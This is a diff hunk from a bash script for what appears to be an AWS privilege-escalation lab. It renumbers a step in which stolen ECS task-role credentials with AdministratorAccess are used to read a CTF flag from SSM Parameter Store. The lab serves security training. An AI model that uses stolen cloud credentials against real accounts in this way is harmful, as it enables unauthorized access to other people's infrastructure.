@@ -402,13 +402,12 @@ if [ -n "$STOLEN_ACCESS_KEY" ] && [ -n "$STOLEN_SECRET_KEY" ] && [ -n "$STOLEN_S
     echo ""
 
 
-echo -e "${YELLOW}Step 11: Escalation is proven by the CTF flag capture step (below)${NC}"
     echo ""
 
-    # Step 11: Capture the CTF flag
+    # Step 10: Capture the CTF flag
     # [EXPLOIT] The stolen task role credentials have AdministratorAccess, which grants
     # ssm:GetParameter implicitly. Use those credentials to read the scenario flag.
-    echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
+    echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
     FLAG_PARAM_NAME="/pathfinding-labs/flags/ecs-006-to-admin"
     show_attack_cmd "Attacker (task role)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
     FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
